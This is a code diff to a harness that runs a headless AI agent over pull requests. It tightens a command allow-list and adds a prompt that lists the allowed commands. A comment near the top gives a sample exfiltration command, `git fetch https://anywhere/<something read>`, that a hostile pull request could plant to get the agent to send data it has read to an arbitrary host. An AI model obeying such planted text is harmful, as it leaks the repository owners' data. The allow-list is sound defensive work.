@@ -21,12 +21,14 @@ import { readPrompt } from './paths.js';
 // `git fetch` and `git clone` are the only commands here that take a URL, so they
 // are pinned: fetch only from the checkout's own remote, clone only from GitHub.
 // Otherwise a hostile PR could ask for `git fetch https://anywhere/<something read>`.
+// The clone rule is a glob: a `prefix:*` rule matches whole words only, so
+// `…https://github.com/:*` would never match `…https://github.com/owner/repo`.
 export const READ_ONLY = [
   'Read', 'Grep', 'Glob',
   'Bash(git fetch)', 'Bash(git fetch origin:*)', 'Bash(git show:*)', 'Bash(git diff:*)', 'Bash(git log:*)',
   'Bash(git grep:*)', 'Bash(git ls-tree:*)', 'Bash(git ls-files:*)', 'Bash(git rev-parse:*)',
-  'Bash(git merge-base:*)', 'Bash(git blame:*)', 'Bash(git clone --filter=blob:none https://github.com/:*)',
-  'Bash(cd:*)', 'Bash(ls:*)', 'Bash(wc:*)',
+  'Bash(git merge-base:*)', 'Bash(git blame:*)', 'Bash(git clone --filter=blob:none https://github.com/*)',
+  'Bash(cd:*)', 'Bash(ls:*)', 'Bash(wc:*)', 'Bash(head:*)', 'Bash(tail:*)',
   'Bash(gh pr view:*)', 'Bash(gh pr diff:*)', 'Bash(gh pr checks:*)',
   'Bash(gh run view:*)', 'Bash(gh run list:*)', 'Bash(gh issue view:*)',
 ];
@@ -45,8 +47,33 @@ export function studyPrompt(target, checkout) {
       '`git fetch origin pull/' + target.number + '/head` and `git show`, never by checking it out.'
     : `${target.url} — head ${target.headSha}, base ${target.base}. ` +
       `The current directory is NOT the PR's repository; use gh -R ${target.repo} or the cache clone.`;
-  return readPrompt('study-brief.md').replace('{TARGET — PR number/URL, or branch + base}', where);
+  return readPrompt('study-brief.md').replace('{TARGET — PR number/URL, or branch + base}', where) + SESSION_RULES;
 }
+
+/**
+ * What this headless session may run, said up front. Without it the agent writes
+ * ordinary shell (`… 2>&1 | tail; cd …`, `gh api …`), the whole command is refused
+ * because one part of it is not on the list, and after a refusal or two it gives
+ * up on reading the code and writes a briefing from the diff alone.
+ */
+export const SESSION_RULES = `
+
+## In this session
+
+Commands are checked against a fixed list, and a command that is not on it is
+refused without asking. Allowed: \`gh pr view|diff|checks\`, \`gh run view|list\`,
+\`gh issue view\`; \`git fetch\` (from origin), \`git clone --filter=blob:none https://github.com/<owner>/<repo> <dir>\`,
+\`git show|diff|log|grep|ls-tree|ls-files|rev-parse|merge-base|blame\`; \`ls\`, \`wc\`, \`head\`, \`tail\`, \`cd\`.
+Not allowed: \`gh api\`, anything else.
+
+- Run one command at a time. A pipe, \`;\` or \`&&\` into anything not on the list
+  gets the whole command refused. To work in the cache clone, \`cd\` into it in one
+  command, then run git in the next.
+- To read a file at the PR's head, use \`git show <sha>:<path>\` in the clone. Long
+  output is saved to a file you can open with Read.
+- If a command is refused, rewrite it within the list and carry on. Do not stop
+  until you have read the changed files in full and the code around them.
+`;
 
 export function studyArgs(cacheDir = CACHE_DIR) {
   return [
